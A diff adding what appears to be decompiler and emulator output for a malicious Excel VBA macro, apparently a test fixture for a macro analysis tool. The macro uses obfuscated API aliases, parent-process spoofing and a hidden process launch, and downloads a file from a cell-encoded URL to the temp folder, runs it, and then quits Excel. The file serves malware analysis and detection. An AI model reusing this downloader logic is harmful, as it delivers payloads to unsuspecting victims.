@@ -1,0 +1,207 @@
+PCODE:project                                    , Decode          , project=1 source=xl/vbaProject.bin
+PCODE:Questa_cartella_di_lavoro                 , Decode          , compiled_size=819, body_size=14, lines=1, instructions=1
+PCODE:Foglio1                                   , Decode          , compiled_size=15676, body_size=5086, lines=256, instructions=534
+PCODE:Foglio1:0                                 , Declaration     , NjiKol = 260
+PCODE:Foglio1:1                                 , Decompiled      , #If (VBA7 and Win64) Then
+PCODE:Foglio1:3                                 , Decompiled      , Type PROCESS_INFORMATION
+PCODE:Foglio1:4                                 , Declaration     , hProcess
+PCODE:Foglio1:5                                 , Declaration     , hThread
+PCODE:Foglio1:6                                 , Declaration     , dwProcessId As Long
+PCODE:Foglio1:7                                 , Declaration     , dwThreadId As Long
+PCODE:Foglio1:8                                 , Decompiled      , EndType
+PCODE:Foglio1:10                                , Decompiled      , Type PROCESSENTRY32
+PCODE:Foglio1:11                                , Declaration     , dwSize As Long
+PCODE:Foglio1:12                                , Declaration     , cntUsage As Long
+PCODE:Foglio1:13                                , Declaration     , th32ProcessID As Long
+PCODE:Foglio1:14                                , Declaration     , th32DefaultHeapID As Long
+PCODE:Foglio1:15                                , Declaration     , th32DefaultHeapIDB As Long
+PCODE:Foglio1:16                                , Declaration     , th32ModuleID As Long
+PCODE:Foglio1:17                                , Declaration     , cntThreads As Long
+PCODE:Foglio1:18                                , Declaration     , th32ParentProcessID As Long
+PCODE:Foglio1:19                                , Declaration     , pcPriClassBase As Long
+PCODE:Foglio1:20                                , Declaration     , pcPriClassBaseB As Long
+PCODE:Foglio1:21                                , Declaration     , dwFlags As Long
+PCODE:Foglio1:22                                , Declaration     , szExeFile dimensions=[NjiKol]
+PCODE:Foglio1:23                                , Decompiled      , EndType
+PCODE:Foglio1:25                                , Decompiled      , Type STARTUP_INFO
+PCODE:Foglio1:26                                , Declaration     , cb As Long
+PCODE:Foglio1:27                                , Declaration     , lpReserved As String
+PCODE:Foglio1:28                                , Declaration     , lpDesktop As String
+PCODE:Foglio1:29                                , Declaration     , lpTitle As String
+PCODE:Foglio1:30                                , Declaration     , dwX As Long
+PCODE:Foglio1:31                                , Declaration     , dwY As Long
+PCODE:Foglio1:32                                , Declaration     , dwXSize As Long
+PCODE:Foglio1:33                                , Declaration     , dwYSize As Long
+PCODE:Foglio1:34                                , Declaration     , dwXCountChars As Long
+PCODE:Foglio1:35                                , Declaration     , dwYCountChars As Long
+PCODE:Foglio1:36                                , Declaration     , dwFillAttribute As Long
+PCODE:Foglio1:37                                , Declaration     , dwFlags As Long
+PCODE:Foglio1:38                                , Declaration     , wShowWindow As Integer
+PCODE:Foglio1:39                                , Declaration     , cbReserved2 As Integer
+PCODE:Foglio1:40                                , Declaration     , lpReserved2
+PCODE:Foglio1:41                                , Declaration     , hStdInput
+PCODE:Foglio1:42                                , Declaration     , hStdOutput
+PCODE:Foglio1:43                                , Declaration     , hStdError
+PCODE:Foglio1:44                                , Decompiled      , EndType
+PCODE:Foglio1:51                                , Decompiled      , Type STARTUPINFOEX
+PCODE:Foglio1:52                                , Declaration     , STARTUPINFO As STARTUP_INFO
+PCODE:Foglio1:53                                , Declaration     , lpAttributelist
+PCODE:Foglio1:54                                , Decompiled      , EndType
+PCODE:Foglio1:80                                , Decompiled      , #Else
+PCODE:Foglio1:84                                , Decompiled      , Type PROCESS_INFORMATION
+PCODE:Foglio1:85                                , Declaration     , hProcess As Long
+PCODE:Foglio1:86                                , Declaration     , hThread As Long
+PCODE:Foglio1:87                                , Declaration     , dwProcessId As Long
+PCODE:Foglio1:88                                , Declaration     , dwThreadId As Long
+PCODE:Foglio1:89                                , Decompiled      , EndType
+PCODE:Foglio1:93                                , Decompiled      , Type STARTUP_INFO
+PCODE:Foglio1:94                                , Declaration     , cb As Long
+PCODE:Foglio1:95                                , Declaration     , lpReserved As String
+PCODE:Foglio1:96                                , Declaration     , lpDesktop As String
+PCODE:Foglio1:97                                , Declaration     , lpTitle As String
+PCODE:Foglio1:98                                , Declaration     , dwX As Long
+PCODE:Foglio1:99                                , Declaration     , dwY As Long
+PCODE:Foglio1:100                               , Declaration     , dwXSize As Long
+PCODE:Foglio1:101                               , Declaration     , dwYSize As Long
+PCODE:Foglio1:102                               , Declaration     , dwXCountChars As Long
+PCODE:Foglio1:103                               , Declaration     , dwYCountChars As Long
+PCODE:Foglio1:104                               , Declaration     , dwFillAttribute As Long
+PCODE:Foglio1:105                               , Declaration     , dwFlags As Long
+PCODE:Foglio1:106                               , Declaration     , wShowWindow As Integer
+PCODE:Foglio1:107                               , Declaration     , cbReserved2 As Integer
+PCODE:Foglio1:108                               , Declaration     , lpReserved2
+PCODE:Foglio1:109                               , Declaration     , hStdInput
+PCODE:Foglio1:110                               , Declaration     , hStdOutput
+PCODE:Foglio1:111                               , Declaration     , hStdError
+PCODE:Foglio1:112                               , Decompiled      , EndType
+PCODE:Foglio1:114                               , Decompiled      , Type PROCESSENTRY32
+PCODE:Foglio1:115                               , Declaration     , dwSize As Long
+PCODE:Foglio1:116                               , Declaration     , cntUsage As Long
+PCODE:Foglio1:117                               , Declaration     , th32ProcessID As Long
+PCODE:Foglio1:118                               , Declaration     , th32DefaultHeapID As Long
+PCODE:Foglio1:119                               , Declaration     , th32ModuleID As Long
+PCODE:Foglio1:120                               , Declaration     , cntThreads As Long
+PCODE:Foglio1:121                               , Declaration     , th32ParentProcessID As Long
+PCODE:Foglio1:122                               , Declaration     , pcPriClassBase As Long
+PCODE:Foglio1:123                               , Declaration     , dwFlags As Long
+PCODE:Foglio1:124                               , Declaration     , szExeFile dimensions=[NjiKol]
+PCODE:Foglio1:125                               , Decompiled      , EndType
+PCODE:Foglio1:127                               , Decompiled      , Type STARTUPINFOEX
+PCODE:Foglio1:128                               , Declaration     , STARTUPINFO As STARTUP_INFO
+PCODE:Foglio1:129                               , Declaration     , lpAttributelist As Long
+PCODE:Foglio1:130                               , Decompiled      , EndType
+PCODE:Foglio1:132                               , Decompiled      , comment "    Private Declare Function Malberto Lib \"kernel32\" Alias \"GetProcessHeap\" () As Long"
+PCODE:Foglio1:137                               , Decompiled      , comment "Private Declare Function Yellomos Lib \"kernel32.dll\" Alias \"OpenProcess\" (        ByVal dwAccess As Long,        ByVal fInherit As Integer,        ByVal hObject As Long    ) As Long"
+PCODE:Foglio1:139                               , Decompiled      , comment "         Private Declare Function PintoFonto Lib \"kernel32\" Alias \"CreateProcessA\" (        ByVal lpApplicationName As String,        ByVal lpCommandLine As String,        lpProcessAttributes As Any,        lpThreadAttributes As Any,        ByVal bInheritHandles As Long,        ByVal dwCreationFlags As Long,        lpEnvironment As Any,        ByVal lpCurrentDriectory As String,        ByVal lpStartupInfo As Long,        lpProcessInformation As PROCESS_INFORMATION    ) As Long"
+PCODE:Foglio1:141                               , Decompiled      , comment "    Private Declare Function Miuuures Lib \"kernel32.dll\" Alias \"CreateToolhelp32Snapshot\" (        ByVal dwFlags As Integer,        ByVal th32ProcessID As Integer    ) As Long"
+PCODE:Foglio1:143                               , Decompiled      , comment "    Private Declare Function Famifigi Lib \"kernel32.dll\" Alias \"Process32First\" (        ByVal hSnapshot As Long,        ByRef lppe As PROCESSENTRY32    ) As Boolean"
+PCODE:Foglio1:145                               , Decompiled      , comment "    Private Declare Function DEsformio Lib \"kernel32.dll\" Alias \"Process32Next\" (        ByVal hSnapshot As Long,        ByRef lppe As PROCESSENTRY32    ) As Boolean"
+PCODE:Foglio1:150                               , Decompiled      , comment "        Private Declare Function fantomoos Lib \"kernel32\" Alias \"HeapAlloc\" (        ByVal hHeap As Long, ByVal dwFlags As Long,        ByVal dwBytes As Long    ) As Long"
+PCODE:Foglio1:152                               , Decompiled      , comment "    Private Declare Function NimKioDios Lib \"urlmon\" Alias\"URLDownloadToFileA\" (ByVal pCaller As Long, ByVal szURL As String, ByValszFileName As String, ByVal dwReserved As Long, ByVal lpfnCB As Long) As Long"
+PCODE:Foglio1:154                               , Decompiled      , comment "    Private Declare Function Constamios Lib \"kernel32\" Alias \"InitializeProcThreadAttributeList\" (        ByVal lpAttributelist As Long,        ByVal dwAttributeCount As Integer,        ByVal dwFlags As Integer,        ByRef lpSize As Integer    ) As Boolean"
+PCODE:Foglio1:156                               , Decompiled      , comment "    Private Declare Function Tremious Lib \"kernel32\" Alias \"UpdateProcThreadAttribute\" (        ByVal lpAttributelist As Long,        ByVal dwFlags As Integer,        ByVal lpAttribute As Long,        ByRef lpValue As Long,        ByVal cbSize As Integer,        ByRef lpPreviousValue As Integer,        ByRef lpReturnSize As Integer    ) As Boolean"
+PCODE:Foglio1:158                               , Decompiled      , #End If
+PCODE:Foglio1:160                               , Decompiled      , comment ""
+PCODE:Foglio1:162                               , Declaration     , fu As Integer
+PCODE:Foglio1:163                               , Decompiled      , fu = 1
+PCODE:Foglio1:164                               , Declaration     , eed As PROCESS_INFORMATION
+PCODE:Foglio1:165                               , Decompiled      , #If (VBA7 and Win64) Then
+PCODE:Foglio1:166                               , Declaration     , fgt
+PCODE:Foglio1:167                               , Decompiled      , #Else
+PCODE:Foglio1:168                               , Declaration     , fgt As Long
+PCODE:Foglio1:169                               , Decompiled      , #End If
+PCODE:Foglio1:171                               , Declaration     , sNull As String
+PCODE:Foglio1:172                               , Declaration     , muj As Integer
+PCODE:Foglio1:173                               , Declaration     , ribbo As Integer
+PCODE:Foglio1:174                               , Declaration     , threadAttribSize As Integer
+PCODE:Foglio1:178                               , Declaration     , aza As STARTUPINFOEX
+PCODE:Foglio1:180                               , Decompiled      , ribbo = Constamios(byval(0), fu, 0, threadAttribSize)
+PCODE:Foglio1:181                               , Decompiled      , aza.lpAttributelist = fantomoos(Malberto(), 8, threadAttribSize)
+PCODE:Foglio1:182                               , Decompiled      , ribbo = Constamios(aza.lpAttributelist, fu, (fu - ((7 - 6))), threadAttribSize)
+PCODE:Foglio1:183                               , Decompiled      , muj = Ujgkiow(Trim(HteRommen(3)))
+PCODE:Foglio1:184                               , Decompiled      , fgt = Yellomos(2035711, 0, muj)
+PCODE:Foglio1:186                               , Decompiled      , ribbo = Tremious(aza.lpAttributelist, 0, 131072, fgt, (len fgt), byval(0), byval(0))
+PCODE:Foglio1:188                               , Decompiled      , aza.STARTUPINFO.cb = (lenb aza)
+PCODE:Foglio1:188                               , Decompiled      , aza.STARTUPINFO.dwFlags = 1
+PCODE:Foglio1:189                               , Decompiled      , aza.STARTUPINFO.wShowWindow = 0
+PCODE:Foglio1:190                               , Decompiled      , ribbo = PintoFonto(sNull, WT, byval(0), byval(0), 1, (524288 or 16), byval(0), sNull, VarPtr(aza), eed)
+PCODE:Foglio1:200                               , Decompiled      , seFV = 2
+PCODE:Foglio1:201                               , Decompiled      , tggy = CreateObject("Scripting.FileSystemObject")
+PCODE:Foglio1:202                               , Decompiled      , FnUios = tggy.GetSpecialFolder((0 + seFV))
+PCODE:Foglio1:203                               , Decompiled      , FnUios = (((FnUios & "\\") & (abs Application.WindowState)) & ".")
+PCODE:Foglio1:207                               , Declaration     , siblec As Boolean
+PCODE:Foglio1:208                               , Declaration     , lokji As PROCESSENTRY32
+PCODE:Foglio1:209                               , Decompiled      , lokji.dwSize = (len lokji)
+PCODE:Foglio1:210                               , Decompiled      , #If (Win64 and VBA7) Then
+PCODE:Foglio1:211                               , Declaration     , apmio
+PCODE:Foglio1:212                               , Decompiled      , #Else
+PCODE:Foglio1:213                               , Declaration     , apmio As Long
+PCODE:Foglio1:214                               , Decompiled      , #End If
+PCODE:Foglio1:215                               , Decompiled      , apmio = Miuuures(2, byval(0))
+PCODE:Foglio1:216                               , Decompiled      , siblec = Famifigi(apmio, lokji)
+PCODE:Foglio1:218                               , Decompiled      , Do
+PCODE:Foglio1:219                               , Decompiled      , gji = lokji.szExeFile
+PCODE:Foglio1:219                               , Decompiled      , kjio = (len xds)
+PCODE:Foglio1:220                               , Decompiled      , If (("" & miYY(("" & gji), (0 + kjio))) = LCase(xds)) Then
+PCODE:Foglio1:221                               , Decompiled      , Ujgkiow = lokji.th32ProcessID
+PCODE:Foglio1:222                               , Decompiled      , siblec = 0
+PCODE:Foglio1:223                               , Decompiled      , Else
+PCODE:Foglio1:224                               , Decompiled      , siblec = DEsformio(apmio, lokji)
+PCODE:Foglio1:225                               , Decompiled      , End If
+PCODE:Foglio1:226                               , Decompiled      , Loop While siblec
+PCODE:Foglio1:229                               , Decompiled      , henTi = NimKioDios(0, HteRommen(2), FnUios, msoPictureTypePNG, msoSegmentLine)
+PCODE:Foglio1:230                               , Decompiled      , Zlivers = eRivooH((HteRommen(1) & FnUios))
+PCODE:Foglio1:230                               , Decompiled      , Workbooks.Application.DisplayAlerts = false
+PCODE:Foglio1:230                               , Decompiled      , Application.Quit
+PCODE:Foglio1:233                               , Decompiled      , gvineus = Cells(nj, ko)
+PCODE:Foglio1:236                               , Decompiled      , miYY = Left(fr, okh)
+PCODE:Foglio1:239                               , Declaration     , dmiu dimensions=[3]
+PCODE:Foglio1:240                               , Decompiled      , For ve = 301 To 324
+PCODE:Foglio1:241                               , Decompiled      , cfrt = 4
+PCODE:Foglio1:242                               , Decompiled      , k = ("" & gvineus((0 + ve), (cfrt - 1)))
+PCODE:Foglio1:242                               , Decompiled      , u = ("" & gvineus((0 + ve), (cfrt + 0)))
+PCODE:Foglio1:244                               , Decompiled      , ze = (ze & Mid(k, (u + 1), 2))
+PCODE:Foglio1:245                               , Decompiled      , If (ve = 306) Then
+PCODE:Foglio1:245                               , Decompiled      , mo = ze
+PCODE:Foglio1:245                               , Decompiled      , ze = ""
+PCODE:Foglio1:245                               , Decompiled      , End If
+PCODE:Foglio1:246                               , Decompiled      , If (ve = 318) Then
+PCODE:Foglio1:246                               , Decompiled      , ki = ze
+PCODE:Foglio1:246                               , Decompiled      , ze = ""
+PCODE:Foglio1:246                               , Decompiled      , End If
+PCODE:Foglio1:247                               , Decompiled      , Next
+PCODE:Foglio1:248                               , Decompiled      , dmiu(1) = mo
+PCODE:Foglio1:248                               , Decompiled      , dmiu(2) = Left(ki, ((len ki) - 1))
+PCODE:Foglio1:248                               , Decompiled      , dmiu(3) = ("e" & ze)
+PCODE:Foglio1:249                               , Decompiled      , HteRommen = dmiu
+PCODE:Foglio1:180                                , FullEvaluation    , fu -> 1
+PCODE:Foglio1:180                                , PartialEvaluation , Constamios(0, 1, 0, threadAttribSize)
+PCODE:Foglio1:182                                , PartialEvaluation , Constamios(aza.lpAttributelist, 1, 0, threadAttribSize)
+PCODE:Foglio1:183                                , CallEvaluation    , Ujgkiow(Trim(HteRommen(3)))
+PCODE:Foglio1:183                                , PartialEvaluation , Trim(HteRommen(3))
+PCODE:Foglio1:183                                , CallEvaluation    , HteRommen(3)
+PCODE:Foglio1:184                                , HostAction        , kernel32.dll!OpenProcess(2035711, 0, muj)
+PCODE:Foglio1:186                                , UnresolvedValue   , fgt <- kernel32.dll!OpenProcess(2035711, 0, muj); using symbolic name
+PCODE:Foglio1:186                                , PartialEvaluation , Tremious(aza.lpAttributelist, 0, 131072, fgt, (len fgt), 0, 0)
+PCODE:Foglio1:190                                , HostAction        , kernel32!CreateProcessA(sNull, WT, 0, 0, 1, 524304, 0, sNull, VarPtr(aza), eed)
+PCODE:Foglio1:190                                , FullEvaluation    , eed.hProcess -> 1
+PCODE:Foglio1:190                                , FullEvaluation    , eed.hThread -> 1
+PCODE:Foglio1:190                                , FullEvaluation    , eed.dwProcessId -> 1
+PCODE:Foglio1:190                                , FullEvaluation    , eed.dwThreadId -> 1
+PCODE:Foglio1:190                                , FullEvaluation    , ribbo -> 1
+PCODE:Foglio1:201                                , FullEvaluation    , tggy -> CreateObject("Scripting.FileSystemObject")
+PCODE:Foglio1:202                                , FullEvaluation    , seFV -> 2
+PCODE:Foglio1:202                                , PartialEvaluation , tggy[Scripting.FileSystemObject].GetSpecialFolder(2)
+PCODE:Foglio1:215                                , PartialEvaluation , Miuuures(2, 0)
+PCODE:Foglio1:216                                , PartialEvaluation , Famifigi(apmio, lokji)
+PCODE:Foglio1:224                                , PartialEvaluation , DEsformio(apmio, lokji)
+PCODE:Foglio1:229                                , HostAction        , urlmon!URLDownloadToFileA(0, HteRommen(2), FnUios, msoPictureTypePNG, msoSegmentLine)
+PCODE:Foglio1:230                                , CallEvaluation    , eRivooH((HteRommen(1) & FnUios))
+PCODE:Foglio1:230                                , CallEvaluation    , HteRommen(1)
+PCODE:Foglio1:230                                , HostAction        , Application.Quit
+PCODE:Foglio1:233                                , PartialEvaluation , Cells(nj, ko)
+PCODE:Foglio1:236                                , PartialEvaluation , Left(fr, okh)
+PCODE:Foglio1:240                                , FullEvaluation    , ve -> 301
+PCODE:Foglio1:244                                , StringValue       , k -> "fingeremreo"
+PCODE:Foglio1:244                                , StringValue       , u -> "8"
+PCODE:Foglio1:244                                , PartialEvaluation , Mid("fingeremreo", ("8" + 1), 2)
